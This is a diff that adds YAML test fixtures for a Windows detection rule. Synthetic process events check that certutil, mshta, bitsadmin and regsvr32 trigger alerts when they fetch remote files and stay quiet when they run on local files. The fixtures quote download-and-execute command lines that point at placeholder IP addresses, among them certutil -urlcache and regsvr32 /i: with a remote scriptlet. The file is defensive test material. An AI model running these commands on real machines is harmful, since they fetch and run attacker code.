@@ -1,0 +1,34 @@
+cases:
+  - name: certutil fetches a payload into the temp folder
+    expect: alert
+    count: 1
+    rows:
+      DeviceProcessEvents:
+        - Timestamp: -20m
+          ReportId: 2001
+          DeviceId: 5a0c8e3b77
+          DeviceName: hr-laptop-12
+          AccountName: priya
+          AccountDomain: contoso
+          AccountSid: S-1-5-21-1004336348-1177238915-682003330-3311
+          FileName: certutil.exe
+          ProcessCommandLine: certutil.exe -urlcache -split -f http://203.0.113.7/a.png C:\Users\Public\a.exe
+          InitiatingProcessFileName: wscript.exe
+          SHA1: 4e1a2b3c4d5e6f708192a3b4c5d6e7f809123456
+          SHA256: 9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
+  - name: mshta, bitsadmin and regsvr32 each reach out
+    expect: alert
+    count: 3
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -10m, ReportId: 2002, DeviceId: 5a0c8e3b77, FileName: mshta.exe, ProcessCommandLine: mshta https://198.51.100.4/update.hta}
+        - {Timestamp: -10m, ReportId: 2003, DeviceId: 5a0c8e3b77, FileName: bitsadmin.exe, ProcessCommandLine: bitsadmin /transfer job /download /priority high https://198.51.100.4/s.exe C:\ProgramData\s.exe}
+        - {Timestamp: -10m, ReportId: 2004, DeviceId: 5a0c8e3b77, FileName: regsvr32.exe, ProcessCommandLine: regsvr32 /s /n /u /i:https://198.51.100.4/file.sct scrobj.dll}
+  - name: An administrator checks a certificate chain and registers a local DLL
+    description: certutil and regsvr32 have everyday jobs that never involve a URL.
+    expect: no_alert
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -15m, ReportId: 2005, DeviceId: 5a0c8e3b77, FileName: certutil.exe, ProcessCommandLine: certutil -verify C:\certs\root.cer}
+        - {Timestamp: -15m, ReportId: 2006, DeviceId: 5a0c8e3b77, FileName: regsvr32.exe, ProcessCommandLine: regsvr32 /s C:\Program Files\Vendor\plugin.dll}
+        - {Timestamp: -15m, ReportId: 2007, DeviceId: 5a0c8e3b77, FileName: mshta.exe, ProcessCommandLine: mshta.exe C:\Program Files\Vendor\setup.hta}
